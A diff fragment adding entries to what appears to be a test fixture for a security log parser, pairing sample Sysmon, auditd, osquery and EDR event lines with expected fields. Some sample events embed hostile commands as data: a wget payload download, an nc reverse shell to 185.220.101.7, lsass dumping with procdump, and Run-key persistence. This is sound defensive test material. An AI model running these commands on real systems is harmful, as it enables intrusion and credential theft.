+  "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Computer>WKS-SYSMON-01.corp.local</Computer></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2026-06-30 13:00:01.123</Data><Data Name='ProcessId'>6644</Data><Data Name='Image'>C:\\Windows\\System32\\cmd.exe</Data><Data Name='CommandLine'>cmd.exe /c ipconfig /all</Data><Data Name='User'>CORP\\jbaker</Data><Data Name='Hashes'>SHA256=a3f5b8c9d0e1f2a3b4c5d6e7f8091a2b3c4d5e6f708192a3b4c5d6e7f8091a2b</Data><Data Name='ParentImage'>C:\\Windows\\explorer.exe</Data></EventData></Event>",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "sysmon-network-connection-eid3",
+  "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon'/><EventID>3</EventID><Computer>SRV-SYSMON-04</Computer></System><EventData><Data Name='UtcTime'>2026-06-30 13:12:44.500</Data><Data Name='ProcessId'>4120</Data><Data Name='Image'>C:\\Windows\\System32\\powershell.exe</Data><Data Name='User'>CORP\\svc_task</Data><Data Name='Protocol'>tcp</Data><Data Name='SourceIp'>10.20.30.40</Data><Data Name='SourcePort'>50120</Data><Data Name='DestinationIp'>146.70.100.5</Data><Data Name='DestinationPort'>443</Data></EventData></Event>",
+  "wantSourceIp": "10.20.30.40",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "sysmon-dns-query-eid22-json",
+  "line": "{\"EventID\":22,\"Provider\":\"Microsoft-Windows-Sysmon\",\"Computer\":\"WKS-SYSMON-09\",\"UtcTime\":\"2026-06-30 13:20:00.000\",\"ProcessId\":\"8899\",\"Image\":\"C:\\\\Program Files\\\\Google\\\\Chrome\\\\chrome.exe\",\"QueryName\":\"c2.evil-domain.example\",\"QueryStatus\":\"0\",\"QueryResults\":\"91.240.118.168;\",\"User\":\"CORP\\\\dwhite\"}",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "windows-security-4688-process-create",
+  "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4688</EventID><Computer>MEMBER-SRV-02.corp.local</Computer></System><EventData><Data Name='SubjectUserName'>rharris</Data><Data Name='SubjectDomainName'>CORP</Data><Data Name='NewProcessId'>0x1a2c</Data><Data Name='NewProcessName'>C:\\Windows\\System32\\net.exe</Data><Data Name='CommandLine'>net user administrator /active:yes</Data><Data Name='ParentProcessName'>C:\\Windows\\System32\\cmd.exe</Data></EventData></Event>",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "windows-security-4624-logon",
+  "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing'/><EventID>4624</EventID><Computer>DC01.corp.local</Computer></System><EventData><Data Name='SubjectUserSid'>S-1-0-0</Data><Data Name='TargetUserName'>administrator</Data><Data Name='TargetDomainName'>CORP</Data><Data Name='LogonType'>10</Data><Data Name='WorkstationName'>JUMPHOST01</Data><Data Name='IpAddress'>10.100.4.55</Data><Data Name='IpPort'>50122</Data><Data Name='LogonProcessName'>Kerberos</Data></EventData></Event>",
+  "wantSourceIp": "10.100.4.55",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "windows-security-4625-logon-fail",
+  "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing'/><EventID>4625</EventID><Computer>WEB-IIS-03.corp.local</Computer></System><EventData><Data Name='TargetUserName'>svc_sql</Data><Data Name='TargetDomainName'>CORP</Data><Data Name='Status'>0xc000006d</Data><Data Name='SubStatus'>0xc0000064</Data><Data Name='LogonType'>3</Data><Data Name='IpAddress'>192.0.2.77</Data><Data Name='IpPort'>0</Data><Data Name='WorkstationName'>-</Data></EventData></Event>",
+  "wantSourceIp": "192.0.2.77",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "auditd-execve-syscall",
+  "line": "type=EXECVE msg=audit(1687905123.456:789): argc=3 a0=\"/bin/bash\" a1=\"-c\" a2=\"wget http://185.220.101.7/x.sh -O /tmp/x.sh\"",
+  "wantFields": {
+   "category": "*"
+  }
+ },
+ {
+  "label": "auditd-syscall-record",
+  "line": "type=SYSCALL msg=audit(1687905123.456:789): arch=c000003e syscall=59 success=yes exit=0 ppid=2201 pid=2299 auid=1001 uid=0 gid=0 euid=0 comm=\"bash\" exe=\"/usr/bin/bash\" key=\"exec_monitor\"",
+  "wantFields": {
+   "category": "*",
+   "action": "*"
+  }
+ },
+ {
+  "label": "auditd-user-auth",
+  "line": "type=USER_AUTH msg=audit(1687905200.111:812): pid=3301 uid=0 auid=4294967295 msg='op=PAM:authentication acct=\"admin\" exe=\"/usr/sbin/sshd\" hostname=203.0.113.44 addr=203.0.113.44 terminal=ssh res=failed'",
+  "wantSourceIp": "203.0.113.44",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "fireeye-hx-alert-json",
+  "line": "{\"msg\":\"alert.detected\",\"appliance\":\"HX-APPLIANCE\",\"hostName\":\"FEYE-EP-06\",\"primaryIP\":\"10.88.2.15\",\"threatType\":\"exploit\",\"alert\":{\"name\":\"POWERSHELL DOWNLOAD (METHODOLOGY)\",\"severity\":\"high\"},\"process\":\"powershell.exe\",\"user\":\"CORP\\\\ateller\",\"action\":\"detected\",\"resolution\":\"ALERT\"}",
+  "wantSourceIp": "10.88.2.15",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "cybereason-malop-json",
+  "line": "{\"malopType\":\"malop\",\"detectionType\":\"ransomware\",\"machineName\":\"CR-EP-13\",\"internalIpAddress\":\"10.99.4.7\",\"userName\":\"CORP\\\\bkhan\",\"rootCauseElementName\":\"encryptor.exe\",\"severity\":\"HIGH\",\"decisionFeature\":\"Ransomware behavior\",\"status\":\"ACTIVE\",\"elementType\":\"Process\"}",
+  "wantSourceIp": "10.99.4.7",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "withsecure-elements-detection",
+  "line": "{\"severity\":\"warning\",\"engine\":\"deepGuard\",\"device\":{\"name\":\"WS-EP-21\",\"ip\":\"10.33.5.8\"},\"details\":{\"name\":\"Suspicious application blocked\",\"threatName\":\"Trojan.GenericKD.44521\",\"filePath\":\"C:\\\\Users\\\\ncooper\\\\Downloads\\\\tool.exe\",\"userName\":\"ncooper\",\"action\":\"blocked\"},\"detectionType\":\"malware\"}",
+  "wantSourceIp": "10.33.5.8",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "uptycs-osquery-process-events",
+  "line": "{\"name\":\"process_events\",\"hostIdentifier\":\"uptycs-linux-05\",\"calendarTime\":\"Tue Jun 30 14:00:01 2026 UTC\",\"action\":\"added\",\"columns\":{\"pid\":\"9921\",\"path\":\"/usr/bin/nc\",\"cmdline\":\"nc -e /bin/bash 185.220.101.7 4444\",\"uid\":\"0\",\"username\":\"root\",\"parent\":\"9900\"}}",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "osquery-socket-events",
+  "line": "{\"name\":\"socket_events\",\"hostIdentifier\":\"osq-web-11\",\"unixTime\":1687906800,\"action\":\"added\",\"columns\":{\"action\":\"connect\",\"pid\":\"3388\",\"path\":\"/usr/bin/python3\",\"remote_address\":\"146.70.100.5\",\"remote_port\":\"8443\",\"local_address\":\"10.7.8.9\",\"local_port\":\"44120\",\"family\":\"2\"}}",
+  "wantSourceIp": "10.7.8.9",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*"
+  }
+ },
+ {
+  "label": "crowdstrike-falcon-dnsrequest",
+  "line": "{\"event_simpleName\":\"DnsRequest\",\"aid\":\"1122334455667788990011223344556677\",\"ComputerName\":\"CS-EP-30\",\"DomainName\":\"malware-c2.example.net\",\"RequestType\":\"1\",\"ContextProcessId\":\"55231\",\"ContextTimeStamp\":\"1687907000.500\"}",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*"
+  }
+ },
+ {
+  "label": "defender-mde-network-connection-json",
+  "line": "{\"Timestamp\":\"2026-06-30T14:20:00Z\",\"DeviceName\":\"win11-mde-08.contoso.com\",\"ActionType\":\"ConnectionSuccess\",\"RemoteIP\":\"104.21.5.6\",\"RemotePort\":443,\"LocalIP\":\"10.120.4.8\",\"LocalPort\":51001,\"Protocol\":\"Tcp\",\"InitiatingProcessFileName\":\"msedge.exe\",\"InitiatingProcessAccountName\":\"kfoster\"}",
+  "wantSourceIp": "10.120.4.8",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "sentinelone-firewall-control",
+  "line": "{\"eventType\":\"firewallControl\",\"agentComputerName\":\"S1-EP-40\",\"agentIpV4\":\"10.12.13.14\",\"ruleName\":\"Block outbound RDP\",\"sourceIp\":\"10.12.13.14\",\"destinationIp\":\"45.83.64.9\",\"destinationPort\":3389,\"action\":\"blocked\",\"protocol\":\"TCP\"}",
+  "wantSourceIp": "10.12.13.14",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*"
+  }
+ },
+ {
+  "label": "carbonblack-cloud-watchlist-ioc",
+  "line": "{\"type\":\"WATCHLIST\",\"category\":\"THREAT\",\"severity\":6,\"device_name\":\"CBC-EP-51\",\"device_username\":\"dgordon\",\"device_internal_ip\":\"10.31.4.19\",\"report_name\":\"ATT&CK Persistence\",\"ioc_hit\":\"reg add HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\",\"process_name\":\"reg.exe\",\"sensor_action\":\"ALLOW\"}",
+  "wantSourceIp": "10.31.4.19",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "cortex-xdr-agent-syslog-leef",
+  "line": "LEEF:2.0|Palo Alto Networks|Cortex XDR|3.0|Malware|cat=Malware\tsev=8\tdevTime=Jun 30 2026 14:30:00\tsrc=10.60.13.5\tusrName=corp\\\\wpayne\tresource=WIN10-XDR-22\tfileName=dropper.exe\tfileHash=b1946ac92492d2347c6235b4d2611184a3d4e5f60718293a4b5c6d7e8f901123\taction=Prevented",
+  "wantSourceIp": "10.60.13.5",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "trendmicro-apexone-c2-detection",
+  "line": "CEF:0|Trend Micro|Apex One|14.0|200|C&C Callback|8|dvchost=TM-EP-33 src=10.45.2.7 dst=185.220.101.7 dpt=443 act=Blocked cat=C&C Callback msg=Suspicious Connection detected suser=DOMAIN\\\\rbryant",
+  "wantSourceIp": "10.45.2.7",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "sophos-web-control-blocked",
+  "line": "{\"type\":\"Event::Endpoint::WebControlViolation\",\"severity\":\"medium\",\"location\":\"SOPH-EP-44\",\"name\":\"Web page blocked: category 'Malware & Fraud'\",\"url\":\"http://bad.example/malware\",\"category\":\"Malware & Fraud\",\"action\":\"blocked\",\"user\":\"jrivera\"}",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "trellix-mcafee-ens-exploit-prevention",
+  "line": "CEF:0|McAfee|Endpoint Security|10.7.0|18060|Exploit Prevention|9|dvchost=ENS-EP-60 suser=CORP\\\\hpatel cs1Label=SignatureName cs1=Buffer Overflow act=blocked cat=Exploit Prevention fname=iexplore.exe src=10.5.9.2",
+  "wantSourceIp": "10.5.9.2",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "kaspersky-hips-block-cef",
+  "line": "CEF:0|KasperskyLab|Security Center|13.0|GNRL_EV_APP_STARTUP_BLOCKED|Application startup blocked|6|dvchost=KL-EP-70 suser=agomez cs1Label=AppName cs1=C:\\\\Users\\\\agomez\\\\suspicious.exe act=Blocked cat=Application Control",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "windows-security-4672-special-privileges",
+  "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing'/><EventID>4672</EventID><Computer>DC02.corp.local</Computer></System><EventData><Data Name='SubjectUserName'>Administrator</Data><Data Name='SubjectDomainName'>CORP</Data><Data Name='SubjectLogonId'>0x3e7</Data><Data Name='PrivilegeList'>SeDebugPrivilege SeTcbPrivilege SeBackupPrivilege</Data></EventData></Event>",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "sysmon-image-load-eid7",
+  "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon'/><EventID>7</EventID><Computer>WKS-SYSMON-15</Computer></System><EventData><Data Name='UtcTime'>2026-06-30 14:45:00.100</Data><Data Name='ProcessId'>7231</Data><Data Name='Image'>C:\\Windows\\System32\\lsass.exe</Data><Data Name='ImageLoaded'>C:\\Users\\Public\\evil.dll</Data><Data Name='Signed'>false</Data><Data Name='Hashes'>SHA256=c1d2e3f4a5b60718293a4b5c6d7e8f90c1d2e3f4a5b60718293a4b5c6d7e8f90</Data></EventData></Event>",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*"
+  }
+ },
+ {
+  "label": "sysmon-registry-set-eid13",
+  "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon'/><EventID>13</EventID><Computer>WKS-SYSMON-18</Computer></System><EventData><Data Name='EventType'>SetValue</Data><Data Name='UtcTime'>2026-06-30 14:50:12.000</Data><Data Name='Image'>C:\\Windows\\System32\\reg.exe</Data><Data Name='TargetObject'>HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater</Data><Data Name='Details'>C:\\ProgramData\\updater.exe</Data><Data Name='User'>CORP\\svc_admin</Data></EventData></Event>",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "elastic-endpoint-file-ransomware",
+  "line": "{\"@timestamp\":\"2026-06-30T15:00:00.000Z\",\"event\":{\"kind\":\"alert\",\"category\":\"file\",\"action\":\"deletion\",\"type\":\"denied\"},\"host\":{\"name\":\"elastic-ep-22\"},\"user\":{\"name\":\"mturner\"},\"file\":{\"path\":\"C:\\\\Users\\\\mturner\\\\Documents\\\\report.docx.locked\",\"extension\":\"locked\"},\"rule\":{\"name\":\"Ransomware Prevention Alert\"},\"process\":{\"name\":\"cryptor.exe\"}}",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "tanium-detect-intel-match",
+  "line": "{\"type\":\"detection\",\"source\":\"Tanium Detect\",\"computerName\":\"TAN-EP-77\",\"ipAddress\":\"10.77.4.30\",\"intelName\":\"Suspicious LSASS Access\",\"matchType\":\"reputation\",\"severity\":\"medium\",\"processPath\":\"C:\\\\Windows\\\\System32\\\\rundll32.exe\",\"user\":\"CORP\\\\ldiaz\",\"sha1\":\"da39a3ee5e6b4b0d3255bfef95601890afd80709\"}",
+  "wantSourceIp": "10.77.4.30",
+  "wantFields": {
+   "category": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "symantec-sep-device-control",
+  "line": "<51>SymantecServer: Site: MainSite, Server: SEPM02, Domain: Default, Category: Device Control, Computer: SEP-EP-88, User: kmorgan, Device blocked: USB Mass Storage Device \\\\Device\\\\USBSTOR, Action: Blocked",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "bitdefender-gravityzone-hyperdetect",
+  "line": "{\"module\":\"hd\",\"computer_name\":\"GZ-EP-91\",\"computer_ip\":\"10.55.9.3\",\"user\":\"fbennett\",\"detection_name\":\"Heuristic.BZC.MSIL.Ransom.44\",\"file_path\":\"C:\\\\Users\\\\fbennett\\\\AppData\\\\Local\\\\Temp\\\\crypto.exe\",\"final_status\":\"quarantined\",\"detection_level\":\"aggressive\",\"attack_type\":\"ransomware\"}",
+  "wantSourceIp": "10.55.9.3",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "cylance-optics-detection",
+  "line": "{\"EventType\":\"DetectionEvent\",\"EventName\":\"detection\",\"Device Name\":\"CYL-OPT-06\",\"IP Address\":\"10.22.11.5\",\"Detection Rule\":\"Credential Dumping\",\"Process Name\":\"procdump.exe\",\"Command Line\":\"procdump.exe -ma lsass.exe out.dmp\",\"User Name\":\"CORP\\\\gsimmons\",\"Severity\":\"High\",\"Action\":\"Detected\"}",
+  "wantSourceIp": "10.22.11.5",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "hostname": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "defender-av-eventlog-1117-action",
+  "line": "2026-06-30T15:30:00.0000000Z Microsoft-Windows-Windows Defender/Operational EventID=1117 Category=Action The antimalware platform performed an action to protect your system from malware. Threat Name: Ransom:Win32/StopCrypt.PB!MTB Action: Remove Severity: Severe Category: Ransom Detection User: CONTOSO\\\\eflores Path: containerfile:_C:\\\\Users\\\\eflores\\\\Downloads\\\\arch.zip",
+  "wantFields": {
+   "category": "*",
+   "action": "*",
+   "user": "*"
+  }
+ },
+ {
+  "label": "auditd-path-record",
+  "line": "type=PATH msg=audit(1687908000.222:901): item=0 name=\"/etc/shadow\" inode=131074 dev=fc:01 mode=0100640 ouid=0 ogid=42 nametype=NORMAL",
+  "wantFields": {
+   "category": "*"
+  }
+ }
 ]
